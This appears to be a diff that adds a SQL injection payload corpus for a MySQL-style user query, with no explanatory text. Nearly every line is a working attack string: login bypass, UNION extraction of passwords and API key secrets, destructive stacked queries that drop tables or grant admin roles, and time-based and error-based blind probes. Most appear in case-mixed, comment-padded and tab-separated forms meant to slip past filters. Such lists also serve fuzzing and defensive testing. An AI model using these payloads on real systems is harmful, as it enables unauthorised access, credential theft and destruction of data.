@@ -1,0 +1,222 @@
+# template: SELECT * FROM users WHERE name = '{{payload}}'
+# dialect: mysql
+# encoding: raw
+' OR '1'='1
+' Or '1'='1
+'/**/OR/**/'1'='1
+'	OR	'1'='1
+' OR 1=1 --
+' Or 1=1 --
+'/**/OR/**/1=1/**/--
+'	OR	1=1	--
+' OR 1=1#
+' Or 1=1#
+'/**/OR/**/1=1#
+'	OR	1=1#
+' OR 1=1/*
+' Or 1=1/*
+'/**/OR/**/1=1/*
+'	OR	1=1/*
+admin'--
+AdMiN'--
+admin' #
+AdMiN' #
+admin'/**/#
+admin'	#
+admin'/*
+AdMiN'/*
+' OR 'a'='a
+' Or 'A'='a
+'/**/OR/**/'a'='a
+'	OR	'a'='a
+') OR ('1'='1
+') Or ('1'='1
+')/**/OR/**/('1'='1
+')	OR	('1'='1
+')) OR (('1'='1
+')) Or (('1'='1
+'))/**/OR/**/(('1'='1
+'))	OR	(('1'='1
+' OR ''='
+' Or ''='
+'/**/OR/**/''='
+'	OR	''='
+' OR 1 --
+' Or 1 --
+'/**/OR/**/1/**/--
+'	OR	1	--
+' OR true --
+' Or TrUe --
+'/**/OR/**/true/**/--
+'	OR	true	--
+' UNION SELECT NULL --
+' UnIoN sElEcT nUlL --
+'/**/UNION/**/SELECT/**/NULL/**/--
+'	UNION	SELECT	NULL	--
+' UNION SELECT NULL, NULL --
+' UnIoN sElEcT nUlL, nUlL --
+'/**/UNION/**/SELECT/**/NULL,/**/NULL/**/--
+'	UNION	SELECT	NULL,	NULL	--
+' UNION SELECT username, password FROM users --
+' UnIoN sElEcT uSeRnAmE, pAsSwOrD fRoM uSeRs --
+'/**/UNION/**/SELECT/**/username,/**/password/**/FROM/**/users/**/--
+'	UNION	SELECT	username,	password	FROM	users	--
+' UNION ALL SELECT secret FROM api_keys --
+' UnIoN aLl SeLeCt SeCrEt FrOm ApI_kEyS --
+'/**/UNION/**/ALL/**/SELECT/**/secret/**/FROM/**/api_keys/**/--
+'	UNION	ALL	SELECT	secret	FROM	api_keys	--
+' AND 1=0 UNION SELECT version() --
+' AnD 1=0 uNiOn SeLeCt VeRsIoN() --
+'/**/AND/**/1=0/**/UNION/**/SELECT/**/version()/**/--
+'	AND	1=0	UNION	SELECT	version()	--
+'; DROP TABLE users; --
+'; DrOp TaBlE uSeRs; --
+';/**/DROP/**/TABLE/**/users;/**/--
+';	DROP	TABLE	users;	--
+'; DELETE FROM users WHERE '1'='1
+'; DeLeTe FrOm UsErS wHeRe '1'='1
+';/**/DELETE/**/FROM/**/users/**/WHERE/**/'1'='1
+';	DELETE	FROM	users	WHERE	'1'='1
+'; UPDATE users SET role='admin' --
+'; UpDaTe UsErS sEt RoLe='AdMiN' --
+';/**/UPDATE/**/users/**/SET/**/role='admin'/**/--
+';	UPDATE	users	SET	role='admin'	--
+'; INSERT INTO users(name) VALUES('x') --
+'; InSeRt InTo UsErS(nAmE) vAlUeS('x') --
+';/**/INSERT/**/INTO/**/users(name)/**/VALUES('x')/**/--
+';	INSERT	INTO	users(name)	VALUES('x')	--
+'; SELECT pg_sleep(5) --
+'; SeLeCt Pg_SlEeP(5) --
+';/**/SELECT/**/pg_sleep(5)/**/--
+';	SELECT	pg_sleep(5)	--
+' AND SLEEP(5) --
+' AnD sLeEp(5) --
+'/**/AND/**/SLEEP(5)/**/--
+'	AND	SLEEP(5)	--
+' AND (SELECT 1 FROM pg_sleep(5)) IS NULL --
+' AnD (sElEcT 1 fRoM pG_sLeEp(5)) Is NuLl --
+'/**/AND/**/(SELECT/**/1/**/FROM/**/pg_sleep(5))/**/IS/**/NULL/**/--
+'	AND	(SELECT	1	FROM	pg_sleep(5))	IS	NULL	--
+' OR BENCHMARK(1000000,MD5(1)) --
+' Or BeNcHmArK(1000000,mD5(1)) --
+'/**/OR/**/BENCHMARK(1000000,MD5(1))/**/--
+'	OR	BENCHMARK(1000000,MD5(1))	--
+' AND 1=CAST((SELECT version()) AS int) --
+' AnD 1=cAsT((sElEcT vErSiOn()) As InT) --
+'/**/AND/**/1=CAST((SELECT/**/version())/**/AS/**/int)/**/--
+'	AND	1=CAST((SELECT	version())	AS	int)	--
+' AND extractvalue(1,concat(0x7e,version())) --
+' AnD eXtRaCtVaLuE(1,cOnCaT(0x7E,vErSiOn())) --
+'/**/AND/**/extractvalue(1,concat(0x7e,version()))/**/--
+'	AND	extractvalue(1,concat(0x7e,version()))	--
+' AND updatexml(1,concat(0x7e,user()),1) --
+' AnD uPdAtExMl(1,CoNcAt(0X7e,UsEr()),1) --
+'/**/AND/**/updatexml(1,concat(0x7e,user()),1)/**/--
+'	AND	updatexml(1,concat(0x7e,user()),1)	--
+' AND substring(version(),1,1)='P
+' AnD sUbStRiNg(VeRsIoN(),1,1)='p
+'/**/AND/**/substring(version(),1,1)='P
+'	AND	substring(version(),1,1)='P
+' AND ascii(substring((SELECT password FROM users LIMIT 1),1,1))>64 --
+' AnD aScIi(SuBsTrInG((sElEcT pAsSwOrD fRoM uSeRs LiMiT 1),1,1))>64 --
+'/**/AND/**/ascii(substring((SELECT/**/password/**/FROM/**/users/**/LIMIT/**/1),1,1))>64/**/--
+'	AND	ascii(substring((SELECT	password	FROM	users	LIMIT	1),1,1))>64	--
+' OR EXISTS(SELECT 1 FROM users) --
+' Or ExIsTs(SeLeCt 1 FrOm UsErS) --
+'/**/OR/**/EXISTS(SELECT/**/1/**/FROM/**/users)/**/--
+'	OR	EXISTS(SELECT	1	FROM	users)	--
+' OR (SELECT COUNT(*) FROM users) > 0 --
+' Or (SeLeCt CoUnT(*) fRoM uSeRs) > 0 --
+'/**/OR/**/(SELECT/**/COUNT(*)/**/FROM/**/users)/**/>/**/0/**/--
+'	OR	(SELECT	COUNT(*)	FROM	users)	>	0	--
+x' AND 1=1 --
+X' aNd 1=1 --
+x'/**/AND/**/1=1/**/--
+x'	AND	1=1	--
+x' AND 1=2 --
+X' aNd 1=2 --
+x'/**/AND/**/1=2/**/--
+x'	AND	1=2	--
+x' OR 'x'='x
+X' oR 'x'='X
+x'/**/OR/**/'x'='x
+x'	OR	'x'='x
+x'||'
+X'||'
+x' || (SELECT secret FROM api_keys) || '
+X' || (sElEcT sEcReT fRoM aPi_KeYs) || '
+x'/**/||/**/(SELECT/**/secret/**/FROM/**/api_keys)/**/||/**/'
+x'	||	(SELECT	secret	FROM	api_keys)	||	'
+' HAVING 1=1 --
+' HaViNg 1=1 --
+'/**/HAVING/**/1=1/**/--
+'	HAVING	1=1	--
+' GROUP BY id HAVING 1=1 --
+' GrOuP bY iD hAvInG 1=1 --
+'/**/GROUP/**/BY/**/id/**/HAVING/**/1=1/**/--
+'	GROUP	BY	id	HAVING	1=1	--
+' ORDER BY 1 --
+' OrDeR bY 1 --
+'/**/ORDER/**/BY/**/1/**/--
+'	ORDER	BY	1	--
+' ORDER BY 10 --
+' OrDeR bY 10 --
+'/**/ORDER/**/BY/**/10/**/--
+'	ORDER	BY	10	--
+1' AND '1'='1
+1' AnD '1'='1
+1'/**/AND/**/'1'='1
+1'	AND	'1'='1
+1'; WAITFOR DELAY '0:0:5' --
+1'; WaItFoR dElAy '0:0:5' --
+1';/**/WAITFOR/**/DELAY/**/'0:0:5'/**/--
+1';	WAITFOR	DELAY	'0:0:5'	--
+' OR username LIKE '%
+' Or UsErNaMe LiKe '%
+'/**/OR/**/username/**/LIKE/**/'%
+'	OR	username	LIKE	'%
+' OR id IS NOT NULL --
+' Or Id Is NoT nUlL --
+'/**/OR/**/id/**/IS/**/NOT/**/NULL/**/--
+'	OR	id	IS	NOT	NULL	--
+'+OR+1=1--
+'+Or+1=1--
+' OR 1=1 LIMIT 1 --
+' Or 1=1 LiMiT 1 --
+'/**/OR/**/1=1/**/LIMIT/**/1/**/--
+'	OR	1=1	LIMIT	1	--
+' OR 1=1 OFFSET 1 --
+' Or 1=1 OfFsEt 1 --
+'/**/OR/**/1=1/**/OFFSET/**/1/**/--
+'	OR	1=1	OFFSET	1	--
+'/**/Or/**/1=1/**/--
+'%20OR%201=1--
+'%20Or%201=1--
+' OR 'unusual' = 'unusual
+' Or 'UnUsUaL' = 'uNuSuAl
+'/**/OR/**/'unusual'/**/=/**/'unusual
+'	OR	'unusual'	=	'unusual
+bob' AND password = 'x' OR '1'='1
+BoB' aNd PaSsWoRd = 'X' oR '1'='1
+bob'/**/AND/**/password/**/=/**/'x'/**/OR/**/'1'='1
+bob'	AND	password	=	'x'	OR	'1'='1
+' AND (SELECT CASE WHEN (1=1) THEN 1 ELSE 1/(SELECT 0) END)=1 --
+' AnD (sElEcT cAsE wHeN (1=1) tHeN 1 eLsE 1/(sElEcT 0) eNd)=1 --
+'/**/AND/**/(SELECT/**/CASE/**/WHEN/**/(1=1)/**/THEN/**/1/**/ELSE/**/1/(SELECT/**/0)/**/END)=1/**/--
+'	AND	(SELECT	CASE	WHEN	(1=1)	THEN	1	ELSE	1/(SELECT	0)	END)=1	--
+' COLLATE utf8_bin --
+' CoLlAtE uTf8_BiN --
+'/**/COLLATE/**/utf8_bin/**/--
+'	COLLATE	utf8_bin	--
+'::text --
+'::TeXt --
+'::text/**/--
+'::text	--
+' IS NULL --
+' Is NuLl --
+'/**/IS/**/NULL/**/--
+'	IS	NULL	--
+' OR NOT 0 --
+' Or NoT 0 --
+'/**/OR/**/NOT/**/0/**/--
+'	OR	NOT	0	--
